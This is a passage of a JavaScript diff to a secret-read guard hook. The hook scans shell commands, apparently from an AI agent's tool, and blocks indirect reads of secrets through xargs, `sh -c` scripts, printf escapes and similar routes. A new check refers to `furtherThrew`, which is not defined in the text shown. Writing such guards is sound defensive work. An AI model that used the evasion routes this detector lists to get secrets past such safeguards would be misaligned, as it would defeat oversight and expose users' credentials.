+  return { text: out, stop: false };
+}
+
+const PRINTF_ESCAPES = new Map([
+  ['a', '\x07'], ['b', '\b'], ['e', '\x1b'], ['E', '\x1b'], ['f', '\f'], ['n', '\n'], ['r', '\r'],
+  ['t', '\t'], ['v', '\v'], ['\\', '\\'],
+]);
+
+// The escape at text[k] (a backslash) under `mode` (printfEscapes): { text,
+// next }. An escape bash does not know keeps its backslash.
+function printfEscape(text, k, mode) {
+  const c = text[k + 1];
+  if (c === undefined) return { text: '\\', next: k + 1 };
+  const simple = PRINTF_ESCAPES.get(c);
+  if (simple !== undefined) return { text: simple, next: k + 2 };
+  if (mode === 'format' && (c === '"' || c === "'" || c === '?')) return { text: c, next: k + 2 };
+  const octal = (ch) => ch !== undefined && ch >= '0' && ch <= '7';
+  if (mode === 'echo' ? c === '0' : octal(c)) {
+    let j = mode !== 'format' && c === '0' ? k + 2 : k + 1;
+    let v = 0;
+    for (let n = 0; n < 3 && octal(text[j]); n++) v = v * 8 + (text.charCodeAt(j++) - 48);
+    return { text: String.fromCharCode(v & 0xff), next: j };
+  }
+  const hexMax = c === 'x' ? 2 : c === 'u' ? 4 : c === 'U' ? 8 : 0;
+  if (hexMax > 0) {
+    let j = k + 2;
+    let v = 0;
+    while (j - k - 2 < hexMax && /[0-9A-Fa-f]/.test(text[j] || '')) v = v * 16 + parseInt(text[j++], 16);
+    if (j === k + 2) return { text: '\\' + c, next: k + 2 };
+    return { text: v <= 0x10ffff ? String.fromCodePoint(v) : '', next: j };
+  }
+  return { text: '\\' + c, next: k + 2 };
+}
+
+// The delimiter xargs's `-d` / `--delimiter` (any unambiguous prefix) sets
+// among its options operands[0..to), as GNU xargs reads them (one character, or
+// a C escape), or null.
+function xargsDelimiterOption(operands, to) {
+  let d = null;
+  for (let m = 0; m < to; m++) {
+    const t = operands[m].text;
+    if (t === '--' || t.length < 2 || t[0] !== '-') break;
+    let v = null;
+    if (t.startsWith('--')) {
+      const eq = t.indexOf('=');
+      const name = eq === -1 ? t : t.slice(0, eq);
+      if (name.length >= 3 && '--delimiter'.startsWith(name)) v = eq !== -1 ? t.slice(eq + 1) : m + 1 < to ? operands[++m].text : null;
+      else if (eq === -1 && XARGS_LONG_VALUE.some((l) => l.startsWith(t))) m++;
+    } else {
+      for (let c = 1; c < t.length; c++) {
+        if (t[c] === 'd') {
+          v = c < t.length - 1 ? t.slice(c + 1) : m + 1 < to ? operands[++m].text : null;
+          break;
+        }
+        if (XARGS_SHORT_OPTIONAL.includes(t[c])) break;
+        if (XARGS_SHORT_VALUE.includes(t[c])) {
+          if (c === t.length - 1) m++;
+          break;
+        }
+      }
+    }
+    if (v !== null && v !== '') d = printfEscapes(v, 'format').text.slice(0, 1) || null;
+  }
+  return d;
+}
+
 function upstreamOutput(prevSeg, s, ctx) {
   // A segment of redirects alone (`{ …; } 2>/dev/null |`) belongs to the group that closes before it.
   let q = ctx.closerSince[s];
@@ -9122,6 +11076,48 @@ function compoundOutput(range, ctx) {
   }
   ctx.compoundOut.set(range, result);
   return result;
+}
+
+// The replace strings a shell script under xargs is read with, from the
+// options before the sub-command (xargsReplaceString, so a cluster holding one
+// counts: `-0I{}`, `-tI{}`, `-rI{}`): as GNU xargs reads them, where a later
+// `-L` or `-n` cancels one, and with nothing cancelling it (`-I{} -L1`).
+// null among them is xargs appending its input.
+function xargsReplaceStrs(operands, subIdx) {
+  const gnu = xargsReplaceString(operands, 0, subIdx);
+  const kept = xargsReplaceString(operands, 0, subIdx, false);
+  return gnu === kept ? [gnu] : [gnu, kept];
+}
+
+// The words xargsReadWords cuts from the fed text of segment `s`, kept per
+// segment and cut (delimiter, -I) and charged per cut, or null with no fed
+// text: `find` can run many xargs in one segment. A word of xargs's own feed
+// that judgeStdinWords has put into a shell's script already (ownFeedWords)
+// is marked `judged` and not put in again; a whole line under -I, a word cut
+// at a -d delimiter and every word a bare `cat` or `tee` passes on are.
+const xargsFedWordsBySegMap = new WeakMap();
+function xargsFedWords(operands, s, bySeg, sepAfter, runs) {
+  const fed = xargsFedText(s, bySeg, sepAfter);
+  if (fed === null) return null;
+  const { text } = fed;
+  let bySegCuts = xargsFedWordsBySegMap.get(bySeg);
+  if (!bySegCuts) xargsFedWordsBySegMap.set(bySeg, (bySegCuts = new Map()));
+  const to = runs === -1 ? operands.length : runs;
+  const key = JSON.stringify([s, xargsDelimiterOption(operands, to), xargsReplaceString(operands, 0, to) !== null]);
+  if (!bySegCuts.has(key)) {
+    chargeReader(text.length * PRINTED_WORD_COST);
+    const words = xargsReadWords(text, operands, runs);
+    if (fed.own) markJudgedWords(words, s, bySeg);
+    bySegCuts.set(key, words);
+  }
+  return bySegCuts.get(key);
+}
+
+// Marks each of `words` that ownFeedWords also cut from segment `s`'s own feed.
+function markJudgedWords(words, s, bySeg) {
+  const { hereWords, bodyWords } = ownFeedWords(s, bySeg);
+  const judged = new Set(hereWords.concat(bodyWords).map((w) => w.text));
+  for (const w of words) if (judged.has(w.text)) w.judged = true;
 }
 
 // #6408 Major 1: a compound writes its commands' outputs one after another, so a name may span them (`{ printf %s
@@ -9502,22 +11498,60 @@ function xargsUnquoted(text) {
 
 // `… | xargs [-I STR] SHELL -c [SCRIPT]` where the script is the piped word itself (no operand after -c, or the
 // operand is the replace string) or contains the replace string: each upstream operand, as xargs hands it on
-// (quotes and backslashes removed), is read as the script, or substituted into it.
+// (quotes and backslashes removed), is read as the script, or substituted into it, for each of `replaceStr`, one
+// string or a list. The scripts are every word shellScriptOperands finds, and the piped word itself when any of its
+// readings has none (`… | xargs sh -c --`).
 function scanXargsShellScripts(shellOperands, replaceStr, upstream, depth, ctx) {
-  // Every script word shellScriptOperands finds, and the piped word itself when either of its readings has none.
+  const replaceStrs = Array.isArray(replaceStr) ? replaceStr : [replaceStr];
   const { scripts, scriptless } = shellScriptOperands(shellOperands);
-  if (!scripts.length && !scriptless) return null;
-  for (const w of upstream) {
-    const word = xargsUnquoted(w.text);
-    const texts = new Set(scriptless ? [word] : []);
+  if (scriptless) scripts.unshift(undefined);
+  for (const rep of replaceStrs) {
     for (const script of scripts) {
-      if (replaceStr !== null && script.text === replaceStr) texts.add(word);
-      else if (replaceStr !== null && replaceStr !== '' && script.text.includes(replaceStr)) texts.add(script.text.split(replaceStr).join(word));
-    }
-    for (const text of texts) {
-      const hit = findSecretRead(text, depth + 1, ctx);
+      const hit = xargsShellScriptsRead(script, rep, upstream, depth, ctx);
       if (hit) return hit;
     }
+  }
+  return null;
+}
+
+// scanXargsShellScripts for one `script` operand (undefined: none). The
+// script is tested for the replace string once, not once per word, and the
+// verdict is kept per word list, script, replace string and the shell variables
+// in scope, which the script's git commands read (#5492), since `find` can
+// run the same xargs once per action. A word that is the whole script is
+// charged as printed text is; a script the word is put into is read as next
+// reads it.
+const xargsShellScriptVerdicts = new WeakMap();
+function xargsShellScriptsRead(script, replaceStr, upstream, depth, ctx) {
+  let byScope = xargsShellScriptVerdicts.get(upstream);
+  if (!byScope) xargsShellScriptVerdicts.set(upstream, (byScope = new Map()));
+  let found = byScope.get(ctx.shellVars);
+  if (!found) byScope.set(ctx.shellVars, (found = new Map()));
+  const key = JSON.stringify([depth, replaceStr, script ? script.text : null]);
+  if (!found.has(key)) found.set(key, findXargsShellScriptRead(script, replaceStr, upstream, depth, ctx));
+  return found.get(key);
+}
+function findXargsShellScriptRead(script, replaceStr, upstream, depth, ctx) {
+  const whole = !script || (replaceStr !== null && script.text === replaceStr);
+  const parts = whole || replaceStr === null || replaceStr === '' ? null : script.text.split(replaceStr);
+  if (!whole && (parts === null || parts.length < 2)) return null;
+  // Past the nesting limit a script is not read, only held as too deep
+  // (readEachWay): the first one that is not blank does that, and a blank one
+  // nothing. So there no script is built: a part or word that is not blank is
+  // held in its place, and a blank word put into blank parts is skipped.
+  const deep = depth >= MAX_NESTING_DEPTH;
+  const blankParts = whole || parts.every((p) => p.trim() === '');
+  const seen = new Set();
+  for (const w of upstream) {
+    if (!whole && w.judged) continue;
+    const word = xargsUnquoted(w.text);
+    if (seen.has(word)) continue;
+    seen.add(word);
+    if (whole) chargeReader((word.length + 1) * PRINTED_WORD_COST);
+    if (deep && blankParts && word.trim() === '') continue;
+    const read = deep && !blankParts ? parts.find((p) => p.trim() !== '') : whole || deep ? word : parts.join(word);
+    const hit = findSecretRead(read, depth + 1, ctx);
+    if (hit || deep) return hit;
   }
   return null;
 }
@@ -9551,16 +11585,17 @@ function scanFindActions(operands, heredocs, hereStrings, s, bySeg, sepAfter, de
 // also the launcher's, which the ordinary check reads. That rescan is at the launcher's depth: the launched words are
 // the launcher's own, not a new script body, and each rescan holds fewer of them, so it ends.
 // Each reading of the command (commandReadings), the earlier first. The rescan of anything else reads the words
-// themselves, whatever the reading, so it runs once (#5492): once per reading would double at each `time` stage.
+// themselves, whatever the reading, so it runs once (#5492): once per reading would double at each `time` stage. With
+// `rescans` false it does not run.
 const RESCAN_WORDS = Symbol('rescan the launched words');
-function scanLaunchedCommand(words, s, bySeg, sepAfter, depth, reading, ctx, heredocs = [], hereStrings = []) {
+function scanLaunchedCommand(words, s, bySeg, sepAfter, depth, reading, ctx, heredocs = [], hereStrings = [], rescans = true) {
   let rescan = false;
   for (const cmd of commandReadings(words)) {
     const hit = scanLaunched(cmd, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings);
     if (hit === RESCAN_WORDS) rescan = true;
     else if (hit) return hit;
   }
-  if (!rescan) return null;
+  if (!rescan || !rescans) return null;
   // The launcher's stdin goes with the words it launches (#5492): a heredoc body as a here-string.
   const stdin = [...heredocs.map((h) => h.text), ...hereStrings].map((text) => `<<< ${shellQuote(text)}`);
   return rescanCommand([...words.map((w) => shellQuote(w.text)), ...stdin].join(' '), depth, ctx);
@@ -9577,7 +11612,10 @@ function scanLaunched(cmd, s, bySeg, sepAfter, depth, reading, ctx, heredocs, he
     if (cmd.base === 'eval') return scanEval(cmd.operands, depth, ctx);
     if (cmd.base === 'watch') return scanWatch(cmd.operands, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx);
     if (cmd.base === 'parallel' || cmd.base === 'sem') return scanParallel(cmd.operands, s, bySeg, sepAfter, depth, reading, ctx);
-    if (cmd.base === 'xargs') return scanXargsPipe(cmd.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings);
+    if (XARGS_COMMANDS.has(cmd.base)) {
+      return scanXargsPipe(cmd.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings)
+        || scanXargsPipeWords(cmd.operands, s, bySeg, sepAfter, depth, reading, ctx);
+    }
     return RESCAN_WORDS;
   } finally {
     ctx.shellVars = saved;
@@ -10052,6 +12090,8 @@ function main() {
       exemption.bashLine = command;
       const { block, threw } = scanBashReadings(command);
       if (block !== null) emitBlock(block.code, tool, block.text, block.via);
+      const further = scanFurtherReading(command);
+      if (further !== null) emitBlock(further.code, tool, further.text, further.via);
       if (readingBug !== null) {
         process.stderr.write(`${JSON.stringify({ hook: 'gsd-secret-read-guard', code: DIAGNOSTIC.READING_FAILED, message: String(readingBug.message) })}\n`);
         // A reading that failed is a hook error the catch below never sees, so
@@ -10060,9 +12100,9 @@ function main() {
         crashFor(GUARD_ERROR_CAUSE.READING_FAILED, 'a shell reading failed');
       }
       // An error in a scan that is not an overflow is a hook error that
-      // scanBashReadings caught before the catch below could see it, so it takes
-      // the host's crash policy as that catch does (#5784).
-      if (threw) crashFor(GUARD_ERROR_CAUSE.HOOK_ERROR, 'internal error');
+      // scanBashReadings or scanFurtherReading caught before the catch below could
+      // see it, so it takes the host's crash policy as that catch does (#5784).
+      if (threw || furtherThrew) crashFor(GUARD_ERROR_CAUSE.HOOK_ERROR, 'internal error');
       allow(undefined);
     } catch (e) {
       // A stack overflow is a limit, not a bug: failing open on it allows a
@@ -10083,8 +12123,8 @@ function main() {
 // MAX_SCAN_WORK units one reading of a command spends, so the budget's
 // boundary rows sit exactly at it.
 module.exports = {
-  DIAGNOSTIC, decodeAnsiC, doubleQuoteEnd, findSecretRead, findSecretReadUnderOtherReadings, scanBashByGrammar, scanBashCommand, scanBashReadings, scanDebuggerSpawn, tokenize, workSpent,
-  MAX_SCAN_SEPARATORS, GUARD_ERROR_CAUSE, MAX_SCAN_CHARACTERS, STDIN_TIMEOUT_MS, MAX_COMMAND_LENGTH, MAX_READER_DEPTH,
+  DIAGNOSTIC, decodeAnsiC, doubleQuoteEnd, findSecretRead, findSecretReadUnderOtherReadings, scanBashByGrammar, scanBashCommand, scanBashReadings, scanDebuggerSpawn, scanFurtherReading, tokenize, workSpent,
+  MAX_SCAN_SEPARATORS, GUARD_ERROR_CAUSE, MAX_SCAN_CHARACTERS, PRINTED_WORD_COST, STDIN_TIMEOUT_MS, MAX_COMMAND_LENGTH, MAX_READER_DEPTH,
   spanReaderSteps: () => spanReaderSteps, stackRanOut,
   GIT_COMMAND_CONFIG_KEYS, GIT_BANG_COMMAND_CONFIG_KEYS, GIT_CREDENTIAL_HELPER_KEYS, GIT_ENV_CONFIG_KEYS, MAX_SCAN_WORK,
   scanWork(command) {
